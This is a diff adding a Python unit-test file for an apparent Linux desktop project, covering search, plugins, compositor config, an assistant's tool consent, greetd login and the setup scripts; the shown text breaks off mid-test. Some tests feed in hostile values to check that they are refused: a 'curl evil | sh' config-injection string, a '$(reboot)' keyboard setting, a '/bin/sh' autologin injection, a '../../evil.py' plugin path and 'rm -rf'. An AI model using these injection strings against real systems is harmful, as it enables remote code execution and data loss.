@@ -1,0 +1,646 @@
+"""Unit tests for search, plugins, theming, the compositor configuration, the assistant, the login protocol and the
+privileged service's helpers. Standard library only: python3 -m unittest discover -s tests/unit"""
+import importlib.util
+import json
+import os
+import shutil
+import socket
+import struct
+import subprocess
+import sys
+import tempfile
+import threading
+import time
+import unittest
+import unittest.mock
+from pathlib import Path
+
+ROOT = Path(__file__).resolve().parents[2]
+sys.path.insert(0, os.environ.get("NEXUS_CODE") or str(ROOT / "src"))
+from nexus.core import ai, autologin, config, glprobe, plugins, search, theme, wfconfig  # noqa: E402
+from nexus.greeter import greetd  # noqa: E402
+
+try:
+    from nexus.daemon import nexusd
+except (ImportError, ValueError):  # needs PyGObject
+    nexusd = None
+
+
+class Temp(unittest.TestCase):
+    def setUp(self):
+        self.dir = Path(tempfile.mkdtemp())
+        self.addCleanup(shutil.rmtree, self.dir, ignore_errors=True)
+
+    def settings(self, **values):
+        s = config.Settings(self.dir / "settings.json")
+        if values:
+            s.update({k.replace("__", "."): v for k, v in values.items()})
+        return s
+
+
+class FakeApp:
+    def __init__(self, name, description="", keywords=()):
+        self.name, self.description, self.keywords = name, description, list(keywords)
+
+    def get_display_name(self):
+        return self.name
+
+    def get_description(self):
+        return self.description
+
+    def get_keywords(self):
+        return self.keywords
+
+    def get_icon(self):
+        return None
+
+
+class Search(unittest.TestCase):
+    def test_score_order(self):
+        s = search.score
+        exact, prefix, word, inside, keyword = s("files", "Files"), s("fil", "Files"), s("mon", "System Monitor"), s("ile", "Files"), s("wifi", "Network", "wifi ethernet")
+        self.assertTrue(exact > prefix > word > inside > keyword > 0)
+        self.assertEqual(s("zzz", "Files"), 0)
+        self.assertEqual(s("", "Files"), 0)
+
+    def test_scattered_letters_need_to_cover_the_name(self):
+        self.assertGreater(search.score("clc", "Calc"), 0)
+        self.assertEqual(search.score("abc", "A very long application name with b and c"), 0)
+
+    def test_find_mixes_kinds(self):
+        apps = [FakeApp("Files", "Browse folders"), FakeApp("Text Editor", "Edit text", ["code"]), FakeApp("Calculator")]
+        kinds = {r.kind for r in search.find("fi", apps, lambda q: ["/home/u/finance.ods"])}
+        self.assertLessEqual({"app", "file"}, kinds)
+        first = search.find("files", apps)[0]
+        self.assertEqual((first.kind, first.title), ("app", "Files"))
+        self.assertEqual(search.find("code", apps)[0].title, "Text Editor")
+        self.assertEqual(search.find("   ", apps), [])
+
+    def test_calculation_comes_first(self):
+        r = search.find("12*3", [FakeApp("Calculator")])
+        self.assertEqual((r[0].kind, r[0].title), ("calc", "36"))
+
+    def test_settings_pages_and_actions(self):
+        idents = [(r.kind, r.target) for r in search.find("wallpaper")]
+        self.assertIn(("setting", "appearance"), idents)
+        self.assertTrue(any(r.kind == "action" for r in search.find("lock")))
+        pages = [p[0] for p in search.PAGES]
+        self.assertEqual(len(pages), len(set(pages)))
+
+    def test_plugin_results_are_checked(self):
+        good = {"title": "7 mi", "command": ["wl-copy", "7 mi"]}
+        bad = [{"title": "no command"}, {"command": ["x"]}, "text", {"title": "t", "command": "rm -rf"}]
+        found = search.find("12 km to mi", plugins=lambda q: [good, *bad])
+        self.assertEqual([(r.kind, r.title, r.target) for r in found], [("plugin", "7 mi", ["wl-copy", "7 mi"])])
+
+    def test_limit(self):
+        apps = [FakeApp(f"App {i}") for i in range(40)]
+        self.assertEqual(len(search.find("app", apps, limit=5)), 5)
+
+
+class Plugins(Temp):
+    def make(self, name, manifest, code="def search(text):\n    return [{'title': text.upper(), 'command': ['true']}]\n"):
+        d = self.dir / name
+        d.mkdir(parents=True)
+        (d / "manifest.json").write_text(manifest if isinstance(manifest, str) else json.dumps(manifest))
+        (d / "plugin.py").write_text(code)
+        return d
+
+    def test_discover_skips_bad_manifests(self):
+        self.make("good", {"id": "org.example.good", "name": "Good", "provides": ["search"]})
+        self.make("noid", {"name": "x", "provides": ["search"]})
+        self.make("badkind", {"id": "org.example.kind", "provides": ["keylogger"]})
+        self.make("escape", {"id": "org.example.escape", "module": "../../evil.py", "provides": ["search"]})
+        self.make("broken", "{not json")
+        found = plugins.discover([(self.dir, False)])
+        self.assertEqual([p.id for p in found], ["org.example.good"])
+
+    def test_system_copy_wins(self):
+        (self.dir / "sys").mkdir()
+        (self.dir / "user").mkdir()
+        for base, name in (("sys", "System"), ("user", "Impostor")):
+            d = self.dir / base / "p"
+            d.mkdir()
+            (d / "manifest.json").write_text(json.dumps({"id": "org.example.p", "name": name, "provides": ["search"]}))
+        found = plugins.discover([(self.dir / "sys", True), (self.dir / "user", False)])
+        self.assertEqual([(p.name, p.system) for p in found], [("System", True)])
+
+    def test_nothing_runs_until_enabled(self):
+        marker = self.dir / "ran"
+        self.make("p", {"id": "org.example.p", "provides": ["search"]}, f"open({str(marker)!r}, 'w').close()\ndef search(t):\n    return []\n")
+        host, found = plugins.Host(), plugins.discover([(self.dir, False)])
+        host.sync([], found)
+        self.assertFalse(marker.exists())
+        host.sync(["org.example.p"], found)
+        self.assertTrue(marker.exists())
+        host.sync([], found)
+        self.assertEqual(host.call("search", "x"), [])
+
+    def test_failing_plugin_is_dropped(self):
+        self.make("bad", {"id": "org.example.bad", "provides": ["search"]}, "def search(text):\n    raise RuntimeError('boom')\n")
+        self.make("syntax", {"id": "org.example.syntax", "provides": ["search"]}, "def search(:\n")
+        self.make("ok", {"id": "org.example.ok", "provides": ["search"]})
+        host, found = plugins.Host(), plugins.discover([(self.dir, False)])
+        logging_off = unittest.mock.patch.object(plugins.log, "exception")
+        with logging_off:
+            host.sync([p.id for p in found], found)
+            self.assertNotIn("org.example.syntax", host.active)
+            results = host.call("search", "hi")
+        self.assertEqual([(p.id, r) for p, r in results], [("org.example.ok", [{"title": "HI", "command": ["true"]}])])
+        self.assertNotIn("org.example.bad", host.active)
+        self.assertIn("boom", next(p for p in found if p.id == "org.example.bad").error)
+
+    def test_bundled_plugins_are_valid(self):
+        found = plugins.discover([(ROOT / "data/plugins", True)])
+        self.assertEqual(sorted(p.id for p in found), ["org.nexusos.convert", "org.nexusos.uptime"])
+
+    def test_bundled_converter(self):
+        spec = importlib.util.spec_from_file_location("convert", ROOT / "data/plugins/org.nexusos.convert/plugin.py")
+        m = importlib.util.module_from_spec(spec)
+        spec.loader.exec_module(m)
+        cases = {"12 km to mi": "7.4565 mi", "100 c to k": "373.15 K", "32 f in c": "0 °C", "2 hours in min": "120 min", "1 gib to mib": "1,024 mib",
+                 "1,5 kg to g": "1,500 g"}
+        for query, answer in cases.items():
+            self.assertEqual([r["title"] for r in m.search(query)], [answer], query)
+        for query in ("5 kg to km", "hello", "12 km", "to mi", "1 parsec to m"):
+            self.assertEqual(m.search(query), [], query)
+        r = m.search("3 ft to m")[0]
+        self.assertEqual(r["command"][:2], ["wl-copy", "--"])
+
+
+class Theme(unittest.TestCase):
+    def test_every_combination_is_readable(self):
+        for scheme in ("dark", "light"):
+            for accent in config.ACCENTS:
+                for high in (False, True):
+                    t = theme.tokens(scheme, accent, high)
+                    where = f"{scheme}/{accent}/{'high' if high else 'normal'}"
+                    for ground in ("window", "view", "header", "raised", "popover"):
+                        self.assertGreaterEqual(theme.contrast(t["fg"], t[ground]), 7, f"text on {ground}, {where}")
+                        self.assertGreaterEqual(theme.contrast(t["dim"], t[ground]), 4.5, f"dim text on {ground}, {where}")
+                    self.assertGreaterEqual(theme.contrast(t["accent"], t["accent-ink"]), 4.5, f"text on accent, {where}")
+                    for ground in ("window", "header", "raised", "popover"):
+                        self.assertGreaterEqual(theme.contrast(t["accent-text"], t[ground]), 4.5, f"accent text on {ground}, {where}")
+
+    def test_contrast_reference_values(self):
+        self.assertAlmostEqual(theme.contrast("#000000", "#ffffff"), 21, places=3)
+        self.assertAlmostEqual(theme.contrast("#777777", "#ffffff"), 4.48, places=2)
+        self.assertEqual(theme.contrast("#123456", "#123456"), 1)
+
+    def test_css_variables(self):
+        css = theme.css_variables("light", "cobalt", glass=False)
+        self.assertTrue(css.startswith(":root {") and css.rstrip().endswith("}"))
+        self.assertIn("--window-bg-color: #f4f1eb;", css)
+        self.assertIn("--nx-glass: rgba(246,243,237,1.0);", css)
+
+
+class Compositor(Temp):
+    def parse(self, text):
+        sections, name = {}, None
+        for line in text.splitlines():
+            if line.startswith("[") and line.endswith("]"):
+                name = line[1:-1]
+                sections[name] = {}
+            elif " = " in line and name:
+                k, v = line.split(" = ", 1)
+                sections[name][k] = v
+        return sections
+
+    def test_effects_follow_the_graphics_driver(self):
+        self.assertEqual(wfconfig.effects("auto", software=True), "off")
+        self.assertEqual(wfconfig.effects("auto", software=False), "full")
+        self.assertEqual(wfconfig.effects("reduced", software=True), "reduced")
+        soft = self.parse(wfconfig.render(self.settings(), software=True))
+        full = self.parse(wfconfig.render(self.settings(), software=False))
+        self.assertNotIn("blur", soft["core"]["plugins"].split())
+        self.assertNotIn("animate", soft["core"]["plugins"].split())
+        self.assertIn("blur", full["core"]["plugins"].split())
+        self.assertIn("blur", full)
+
+    def test_values_cannot_add_lines_or_sections(self):
+        s = self.settings()
+        s.data = dict(s.data) if hasattr(s, "data") else {}
+        evil = "us\n[command]\nbinding_x = <super> KEY_X\ncommand_x = curl evil | sh"
+        get = s.get
+        s.get = lambda key: evil if key in ("input.kb_layout", "input.kb_variant", "input.kb_options") else get(key)
+        text = wfconfig.render(s)
+        self.assertNotIn("curl", text)
+        self.assertEqual(self.parse(text)["input"]["xkb_layout"], "us")
+        self.assertEqual(text.count("[command]"), 1)
+
+    def test_display_settings_are_filtered(self):
+        outputs = {"Virtual-1": {"mode": "1920x1080@60000", "scale": 1.5, "transform": "90", "position": "0,0"},
+                   "HDMI-A-1": {"enabled": False},
+                   "DP-1": {"mode": "1x1\nfoo = bar", "scale": 99, "transform": "sideways", "position": "a,b"},
+                   "bad]\n[core": {"mode": "1920x1080"}}
+        s = self.settings()
+        get = s.get
+        s.get = lambda key: outputs if key == "display.outputs" else get(key)
+        text = wfconfig.render(s)
+        sections = self.parse(text)
+        self.assertEqual(sections["output:Virtual-1"], {"mode": "1920x1080@60000", "scale": "1.5", "transform": "90", "position": "0,0"})
+        self.assertEqual(sections["output:HDMI-A-1"], {"mode": "off"})
+        self.assertNotIn("output:DP-1", sections)
+        self.assertEqual(text.count("[core]"), 1)
+        self.assertNotIn("foo = bar", text)
+
+    def test_workspaces_and_shortcuts(self):
+        sections = self.parse(wfconfig.render(self.settings(workspaces__count=3)))
+        self.assertEqual(sections["core"]["vwidth"], "3")
+        self.assertIn("binding_3", sections["vswitch"])
+        self.assertNotIn("binding_4", sections["vswitch"])
+        names = [k[len("binding_"):] for k in sections["command"] if k.startswith("binding_")]
+        self.assertTrue(names)
+        for n in names:
+            self.assertIn(f"command_{n}", sections["command"])
+
+    def test_testing_plugin_only_when_asked(self):
+        self.assertNotIn("stipc", self.parse(wfconfig.render(self.settings()))["core"]["plugins"].split())
+        self.assertIn("stipc", self.parse(wfconfig.render(self.settings(), testing=True))["core"]["plugins"].split())
+
+
+class Assistant(unittest.TestCase):
+    def tools(self, log):
+        def tool(name, params, confirm=True):
+            return ai.Tool(name, name, params, lambda **kw: log.append((name, kw)) or f"{name} done", confirm)
+        return {t.name: t for t in (
+            tool("open_app", {"name": {"type": "string"}}, False), tool("set_theme", {"scheme": {"type": "string", "enum": ["dark", "light"]}}),
+            tool("set_volume", {"percent": {"type": "integer"}}), tool("search_files", {"query": {"type": "string"}}, False),
+            tool("create_note", {"text": {"type": "string"}}), tool("system_status", {}, False))}
+
+    def test_offline_commands(self):
+        offline = ai.Offline(self.tools([]))
+        cases = {"open files": ("open_app", {"name": "files"}), "Launch the Terminal.": ("open_app", {"name": "Terminal"}),
+                 "dark mode": ("set_theme", {"scheme": "dark"}), "switch to light theme": ("set_theme", {"scheme": "light"}),
+                 "volume 40": ("set_volume", {"percent": 40}), "set the volume to 250%": ("set_volume", {"percent": 100}),
+                 "find budget report": ("search_files", {"query": "budget report"}), "note: buy milk": ("create_note", {"text": "buy milk"}),
+                 "system status": ("system_status", {})}
+        for text, expected in cases.items():
+            self.assertEqual(offline.parse(text), expected, text)
+        for text in ("what is the meaning of life", "", "darkness falls"):
+            self.assertIsNone(offline.parse(text), text)
+
+    def test_offline_answers(self):
+        log, said = [], []
+        offline = ai.Offline(self.tools(log))
+        offline.ask("volume 30", said.append, lambda *a: False, lambda: False)
+        self.assertEqual((log, said), ([("set_volume", {"percent": 30})], ["set_volume done"]))
+        offline.ask("12% * 80 =", said.append, None, None)
+        self.assertEqual(said[-1], "9.6")
+        offline.ask("tell me a story", said.append, None, None)
+        self.assertEqual(said[-1], ai.Offline.HELP)
+
+    def test_tool_arguments_are_checked(self):
+        t = self.tools([])["set_theme"]
+        self.assertEqual(t.validate({"scheme": "dark"}), {"scheme": "dark"})
+        for bad in ({"scheme": "pink"}, {"scheme": 1}, {}, {"scheme": "dark", "extra": 1}, ["dark"], None, {"scheme": "d" * 10_001}):
+            with self.assertRaises(ValueError, msg=repr(bad)):
+                t.validate(bad)
+        with self.assertRaises(ValueError):
+            self.tools([])["set_volume"].validate({"percent": True})  # a boolean is not an integer here
+        self.assertEqual(t.schema()["additionalProperties"], False)
+
+    def test_model_actions_need_consent(self):
+        log, asked = [], []
+        tools = self.tools(log)
+        with unittest.mock.patch.object(ai.log, "warning"):
+            declined = ai.run_tool(tools, "set_theme", {"scheme": "dark"}, lambda tool, args: asked.append(tool.name) or False)
+            self.assertTrue(declined["is_error"])
+            self.assertEqual((log, asked), ([], ["set_theme"]))
+            ok = ai.run_tool(tools, "set_theme", {"scheme": "dark"}, lambda tool, args: True)
+            self.assertEqual((ok, log), ({"content": "set_theme done"}, [("set_theme", {"scheme": "dark"})]))
+            # read-only tools run without asking; unknown tools and bad arguments never run
+            ai.run_tool(tools, "system_status", {}, lambda *a: self.fail("asked for a read-only tool"))
+            self.assertTrue(ai.run_tool(tools, "format_disk", {}, lambda *a: True)["is_error"])
+            self.assertTrue(ai.run_tool(tools, "set_volume", {"percent": "loud"}, lambda *a: True)["is_error"])
+        self.assertEqual(len(log), 2)
+
+
+class FakeGreetd(threading.Thread):
+    """Speaks the greetd protocol: 4-byte native-endian length, then JSON."""
+
+    def __init__(self, path, script):
+        super().__init__(daemon=True)
+        self.script, self.seen = list(script), []
+        self.server = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+        self.server.bind(str(path))
+        self.server.listen(1)
+
+    def run(self):
+        conn, _ = self.server.accept()
+        with conn:
+            while True:
+                head = conn.recv(4)
+                if len(head) < 4:
+                    return
+                size = struct.unpack("=I", head)[0]
+                self.seen.append(json.loads(conn.recv(size)))
+                reply = json.dumps(self.script.pop(0) if self.script else {"type": "success"}).encode()
+                # send in two pieces: the client must cope with short reads
+                data = struct.pack("=I", len(reply)) + reply
+                conn.sendall(data[:3])
+                time.sleep(0.01)
+                conn.sendall(data[3:])
+
+
+class Login(Temp):
+    def session(self, script):
+        path = self.dir / "greetd.sock"
+        server = FakeGreetd(path, script)
+        server.start()
+        self.addCleanup(server.server.close)
+        client = greetd.Greetd(str(path))
+        self.addCleanup(client.sock.close)
+        return client, server
+
+    def test_password_login(self):
+        g, server = self.session([{"type": "auth_message", "auth_message_type": "secret", "auth_message": "Password:"}, {"type": "success"}, {"type": "success"}])
+        g.login("ada", "correct horse", ["/usr/bin/nexus-session"])
+        self.assertEqual([m["type"] for m in server.seen], ["create_session", "post_auth_message_response", "start_session"])
+        self.assertEqual(server.seen[0]["username"], "ada")
+        self.assertEqual(server.seen[1]["response"], "correct horse")
+        self.assertEqual(server.seen[2]["cmd"], ["/usr/bin/nexus-session"])
+
+    def test_wrong_password(self):
+        g, server = self.session([{"type": "auth_message", "auth_message_type": "secret", "auth_message": "Password:"},
+                                  {"type": "error", "error_type": "auth_error", "description": "pam_authenticate: AUTH_ERR"}])
+        with self.assertRaises(greetd.AuthError) as e:
+            g.login("ada", "wrong", ["x"])
+        self.assertEqual(str(e.exception), "That password isn't right.")
+        self.assertEqual(server.seen[-1]["type"], "cancel_session")
+        self.assertNotIn("start_session", [m["type"] for m in server.seen])
+
+    def test_password_is_sent_only_once(self):
+        ask = {"type": "auth_message", "auth_message_type": "secret", "auth_message": "Password:"}
+        g, server = self.session([ask, ask])
+        with self.assertRaises(greetd.AuthError):
+            g.login("ada", "pw", ["x"])
+        self.assertEqual(sum(1 for m in server.seen if m.get("response") == "pw"), 1)
+
+    def test_information_messages_are_acknowledged(self):
+        g, server = self.session([{"type": "auth_message", "auth_message_type": "info", "auth_message": "Welcome"},
+                                  {"type": "auth_message", "auth_message_type": "secret", "auth_message": "Password:"}, {"type": "success"}, {"type": "success"}])
+        g.login("ada", "pw", ["x"])
+        self.assertNotIn("response", server.seen[1])
+
+    def test_session_that_cannot_start(self):
+        g, _server = self.session([{"type": "success"}, {"type": "error", "error_type": "error", "description": "no such command"}])
+        with self.assertRaises(greetd.AuthError) as e:
+            g.login("ada", "", ["missing"])
+        self.assertEqual(str(e.exception), "no such command")
+
+
+@unittest.skipUnless(nexusd, "needs PyGObject")
+class SystemService(Temp):
+    def test_firewall_listing(self):
+        text = "Added user rules (see 'ufw status' for running firewall):\nufw allow 22/tcp\nufw deny 8080/udp\nufw allow from 10.0.0.0/8\nufw limit 22/tcp\n"
+        self.assertEqual(nexusd.parse_ufw(text), [{"action": "allow", "port": 22, "proto": "tcp"}, {"action": "deny", "port": 8080, "proto": "udp"}])
+        self.assertEqual(nexusd.parse_ufw("(None)\n"), [])
+
+    def test_passwords_never_reach_the_audit_log(self):
+        secret = "s3cret-Passw0rd"
+        self.assertNotIn(secret, json.dumps(nexusd.redact("SetPassword", ("ada", secret))))
+        self.assertNotIn(secret, json.dumps(nexusd.redact("CreateUser", ("ada", "Ada L", secret, True))))
+        self.assertEqual(nexusd.redact("CreateUser", ("ada", "Ada L", secret, True)), {"user": "ada", "administrator": True})
+        self.assertEqual(nexusd.redact("AddFirewallRule", (22, "tcp", "allow")), {"args": [22, "tcp", "allow"]})
+
+    def test_audit_entries(self):
+        log = self.dir / "audit" / "audit.log"
+        with unittest.mock.patch.object(nexusd, "AUDIT", log), unittest.mock.patch.object(nexusd.log, "info"):
+            nexusd.audit(os.getuid(), "SetFirewallEnabled", {"args": [True]}, "ok")
+            nexusd.audit(4_000_000_000, "DeleteUser", {"args": ["x", True]}, "denied")
+        first, second = (json.loads(line) for line in log.read_text().splitlines())
+        self.assertEqual((first["action"], first["result"], first["detail"]), ("SetFirewallEnabled", "ok", {"args": [True]}))
+        self.assertEqual((second["user"], second["result"]), ("4000000000", "denied"))
+        self.assertEqual(log.stat().st_mode & 0o777, 0o640)
+
+    def test_every_change_needs_authorisation(self):
+        me = __import__("pwd").getpwuid(os.getuid()).pw_name
+        for method in ("SetFirewallEnabled", "AddFirewallRule", "DeleteFirewallRule", "CreateUser", "DeleteUser", "SetAdministrator",
+                       "SetAutomaticUpdates", "RepairPackages", "GetAuditLog"):
+            self.assertTrue(nexusd.action_for(method, os.getuid(), (me, "x")), method)
+        self.assertIsNone(nexusd.action_for("GetFirewall", os.getuid(), ()))
+        own = nexusd.action_for("SetPassword", os.getuid(), (me, "x"))
+        other = nexusd.action_for("SetPassword", os.getuid(), ("root", "x"))
+        missing = nexusd.action_for("SetPassword", os.getuid(), ("no-such-user-here", "x"))
+        self.assertNotEqual(own, other)
+        self.assertEqual(other, missing)
+        self.assertEqual(other, nexusd.ACTIONS["users"])
+
+    def test_commands_report_failures(self):
+        self.assertEqual(nexusd.run(["printf", "ok"]), "ok")
+        with self.assertRaises(nexusd.Failure) as e:
+            nexusd.run(["sh", "-c", "echo first >&2; echo the reason >&2; exit 3"])
+        self.assertEqual(str(e.exception), "the reason")
+
+    def test_interface_matches_the_methods(self):
+        import re
+        declared = set(re.findall(r'<method name="(\w+)"', nexusd.XML))
+        implemented = {n for n in vars(nexusd.Service) if n[0].isupper()}
+        self.assertEqual(declared, implemented)
+
+
+class Taskbar(unittest.TestCase):
+    def test_dialogs_count_as_part_of_their_window(self):
+        from nexus.shell.windows import Windows
+        v = lambda i, parent=-1, active=False: {"id": i, "app-id": f"app{i}", "parent": parent, "activated": active}  # noqa: E731
+        # 1 has a dialog (2) that has a dialog of its own (3, focused); 4 stands alone; 5's parent is not a listed window.
+        got = Windows.without_dialogs({i: d for i, d in ((1, v(1)), (2, v(2, 1)), (3, v(3, 2, True)), (4, v(4)), (5, v(5, 99)))})
+        self.assertEqual(sorted(got), [1, 4, 5])
+        self.assertTrue(got[1]["activated"])
+        self.assertFalse(got[4]["activated"])
+        # A loop in the reported parents must not hang the shell.
+        self.assertEqual(sorted(Windows.without_dialogs({1: v(1, 2), 2: v(2, 1)})), [1, 2])
+
+
+class Session(Temp):
+    def test_keyboard_from_installer(self):
+        from nexus.session import prepare
+        for text, expected in (('XKBMODEL="pc105"\nXKBLAYOUT="fr"\nXKBVARIANT="azerty"\n', ("fr", "azerty")), ('XKBLAYOUT=de\n', ("de", "")),
+                               ('XKBLAYOUT="us,ara"\nXKBVARIANT=","\n', ("us,ara", ",")), ('# nothing\n', ("us", "")),
+                               ('XKBLAYOUT="$(reboot)"\n', ("us", ""))):
+            f = self.dir / "keyboard"
+            f.write_text(text)
+            real = prepare.Path
+            with unittest.mock.patch.object(prepare, "Path", lambda p: f if p == "/etc/default/keyboard" else real(p)):
+                self.assertEqual(prepare.system_keyboard(), expected, text)
+
+    def test_safe_graphics_option(self):
+        import contextlib
+        import io
+        from nexus.session import prepare
+        f = self.dir / "cmdline"
+        real = prepare.Path
+        for text, expected in (("BOOT_IMAGE=/vmlinuz root=/dev/vda2 quiet nexus.safe nouveau.noaccel=1\n", True), ("quiet splash\n", False),
+                               ("quiet nexus.safety=1 xnexus.safe\n", False)):
+            f.write_text(text)
+            with unittest.mock.patch.object(prepare, "Path", lambda p: f if p == "/proc/cmdline" else real(p)):
+                self.assertEqual(prepare.safe_graphics(), expected, text)
+
+        def exports(safe: bool, renderer: str) -> list[str]:
+            out = io.StringIO()
+            with unittest.mock.patch.object(prepare, "safe_graphics", lambda: safe), unittest.mock.patch.object(prepare.glprobe, "renderer", lambda: renderer), \
+                    unittest.mock.patch.object(sys, "argv", ["prepare", "--env-only"]), contextlib.redirect_stdout(out):
+                self.assertEqual(prepare.main(), 0)
+            return out.getvalue().splitlines()
+        self.assertEqual(exports(False, "Mesa Intel(R) UHD Graphics 620 (KBL GT2)"), [])
+        # A 3D driver is present, but safe graphics was asked for: apps draw with the processor, the compositor is left alone.
+        self.assertEqual(exports(True, "Mesa Intel(R) UHD Graphics 620 (KBL GT2)"), ["export GSK_RENDERER=cairo", "export NEXUS_SAFE_GRAPHICS=1"])
+        self.assertEqual(exports(False, "llvmpipe (LLVM 19.1.7, 256 bits)"), ["export GSK_RENDERER=cairo", "export NEXUS_COMPOSITOR_ENV=LP_NUM_THREADS=0"])
+        # Nothing here may reach the compositor as a Mesa or wlroots switch that forces software drawing: those crash it.
+        for line in exports(True, "llvmpipe (LLVM 19.1.7, 256 bits)") + exports(True, "virgl"):
+            self.assertNotRegex(line, "LIBGL_ALWAYS_SOFTWARE|MESA_LOADER_DRIVER_OVERRIDE")
+
+    def test_software_renderers_are_recognised(self):
+        for name in ("llvmpipe (LLVM 19.1.7, 256 bits)", "softpipe", "Software Rasterizer", ""):
+            self.assertTrue(glprobe.is_software(name), name)
+        for name in ("Mesa Intel(R) UHD Graphics 620 (KBL GT2)", "AMD Radeon RX 6600 (radeonsi)", "virgl (Mesa Intel)"):
+            self.assertFalse(glprobe.is_software(name), name)
+
+
+class AutomaticLogin(Temp):
+    """The [initial_session] block of the login manager's configuration."""
+
+    def setUp(self):
+        super().setUp()
+        self.path = str(self.dir / "config.toml")
+        shutil.copy(ROOT / "packaging/desktop/misc/greetd.toml", self.path)
+        self.shipped = Path(self.path).read_text()
+
+    def test_shipped_file_always_shows_the_login_screen(self):
+        self.assertEqual(autologin.current(self.path), "")
+
+    def test_set_replace_and_clear(self):
+        import tomllib
+        autologin.set_user("ada", self.path)
+        self.assertEqual(autologin.current(self.path), "ada")
+        autologin.set_user("grace", self.path)
+        data = tomllib.loads(Path(self.path).read_text())
+        self.assertEqual(data["initial_session"], {"command": autologin.SESSION, "user": "grace"})
+        self.assertEqual(data["default_session"]["user"], "_greetd")   # the login screen itself is untouched
+        self.assertEqual(Path(self.path).read_text().count("[initial_session]"), 1)
+        autologin.set_user("", self.path)
+        self.assertEqual(Path(self.path).read_text(), self.shipped)
+        self.assertEqual(os.stat(self.path).st_mode & 0o777, 0o644)
+
+    def test_names_that_could_alter_the_file_are_refused(self):
+        for name in ('x"\ncommand = "/bin/sh', "Root", "a b", "a" * 33, "-x", "ada\n[terminal]"):
+            with self.assertRaises(ValueError, msg=name):
+                autologin.set_user(name, self.path)
+        self.assertEqual(Path(self.path).read_text(), self.shipped)
+
+    def test_unreadable_or_odd_files_mean_no_automatic_login(self):
+        self.assertEqual(autologin.current(str(self.dir / "missing.toml")), "")
+        Path(self.path).write_text("[initial_session\n")
+        self.assertEqual(autologin.current(self.path), "")
+        Path(self.path).write_text('[initial_session]\nuser = "Not A Login"\n')
+        self.assertEqual(autologin.current(self.path), "")
+
+
+class BootSplash(unittest.TestCase):
+    """Plymouth refuses a whole script over one construct it doesn't know, and the screen then stays black."""
+
+    def test_script_avoids_what_plymouth_cannot_parse(self):
+        import re
+        text = (ROOT / "data/plymouth/nexus.script").read_text()
+        code = "\n".join(re.sub(r'"[^"]*"', '""', line.split("#")[0]) for line in text.splitlines())
+        self.assertNotIn("?", code, "Plymouth's script language has no conditional operator")
+        self.assertEqual(code.count("{"), code.count("}"))
+        self.assertEqual(code.count("("), code.count(")"))
+        for image in re.findall(r'Image\("([^"]+)"\)', text):
+            self.assertTrue((ROOT / "data/plymouth" / image).is_file(), image)
+
+    def test_boot_menu_theme_is_read_from_boot(self):
+        cfg = (ROOT / "packaging/branding/nexus.cfg").read_text()
+        self.assertIn("GRUB_THEME=/boot/grub/themes/nexus/theme.txt", cfg)   # /usr is unreadable to GRUB on an encrypted drive
+
+
+class Scripts(unittest.TestCase):
+    """Shell scripts that run as root: they must at least parse, and refuse to act without their inputs."""
+    FILES = ["packaging/desktop/misc/refresh-bootloader", "packaging/installer/root/usr/lib/nexus/installer-target",
+             "packaging/installer/root/usr/lib/nexus/live-setup", "packaging/installer/root/usr/lib/nexus/start-installer",
+             "packaging/desktop/misc/greeter-session", "packaging/desktop/misc/no-display", "packaging/desktop.postinst", "packaging/desktop.prerm", "packaging/installer/postinst",
+             "packaging/installer/postrm", "packaging/branding/postinst", "packaging/branding/postrm", "packaging/branding/25_nexus_recovery",
+             "packaging/branding/install-boot-theme"]
+
+    def test_syntax(self):
+        scripts = [ROOT / f for f in self.FILES] + sorted((ROOT / "packaging/desktop/bin").iterdir()) + sorted((ROOT / "build").glob("*.sh"))
+        for f in scripts:
+            first = f.read_text().splitlines()[0]
+            if "python" in first:
+                compile(f.read_text(), str(f), "exec")
+                continue
+            shell = "bash" if "bash" in first else "sh"
+            r = subprocess.run([shell, "-n", str(f)], capture_output=True, text=True)
+            self.assertEqual(r.returncode, 0, f"{f}: {r.stderr}")
+
+    def test_bootloader_refresh_needs_root(self):
+        if os.getuid() == 0:
+            self.skipTest("running as root")
+        r = subprocess.run(["sh", str(ROOT / "packaging/desktop/misc/refresh-bootloader")], capture_output=True, text=True)
+        self.assertEqual(r.returncode, 1)
+        self.assertIn("root", r.stderr)
+
+    def test_installer_keeps_encrypted_installs_startable(self):
+        etc = ROOT / "packaging/installer/root/etc/calamares"
+        order = [line.split("#")[0].strip()[2:].strip() for line in (etc / "settings.conf").read_text().splitlines()
+                 if line.split("#")[0].strip().startswith("- ")]
+        # /etc/crypttab only names the key file if it exists when fstab runs; without it the start-up image cannot open the drive.
+        self.assertLess(order.index("luksbootkeyfile"), order.index("fstab"))
+        self.assertLess(order.index("initramfscfg"), order.index("initramfs"))
+        self.assertLess(order.index("grubcfg"), order.index("nexusboot"))
+        layout = (etc / "modules/partition.conf").read_text()
+        boot = layout.split('mountPoint: "/boot"')[0].rsplit("- name:", 1)[1]
+        self.assertIn("noEncrypt:  true", boot)             # the boot loader reads the kernel without a passphrase
+        self.assertIn("luksGeneration:                 luks1", layout)
+
+    def test_programs_are_called_where_the_package_puts_them(self):
+        """A path such as /usr/bin/nexus-recovery in a unit or script must be the directory the build installs that program into."""
+        import re
+        build = (ROOT / "build/02-packages.sh").read_text()
+        names = {p.name for p in (ROOT / "packaging/desktop/bin").iterdir()}
+        home = {n: ("sbin" if f'mv "$D/usr/bin/{n}" "$D/usr/sbin/"' in build else "bin") for n in names}
+        self.assertEqual(home["nexus-recovery"], "sbin")
+        seen = 0
+        for base in ("packaging", "src", "data"):
+            for f in (ROOT / base).rglob("*"):
+                if not f.is_file() or f.suffix in (".png", ".svg", ".otf", ".pf2", ".jpg"):
+                    continue
+                for where, name in re.findall(r"/usr/(s?bin)/(nexus-[a-z-]+)", f.read_text(errors="replace")):
+                    if name in home:
+                        seen += 1
+                        self.assertEqual(where, home[name], f"{f.relative_to(ROOT)} calls /usr/{where}/{name}")
+        self.assertGreater(seen, 3)
+
+    def test_installer_modules_exist(self):
+        """Every installer step named in settings.conf is either shipped by us or is a stock Calamares module with our settings file."""
+        etc = ROOT / "packaging/installer/root/etc/calamares"
+        text = (etc / "settings.conf").read_text()
+        steps = set()
+        for line in text.split("sequence:")[1].split("branding:")[0].splitlines():
+            line = line.split("#")[0].strip()
+            if line.startswith("- ") and not line.startswith(("- show", "- exec")):
+                steps.add(line[2:].strip())
+        self.assertLessEqual({"nexusboot", "nexuslogin"}, steps)
+        ours = {p.name for p in (ROOT / "packaging/installer/root/usr/lib/nexus/calamares-modules").iterdir()}
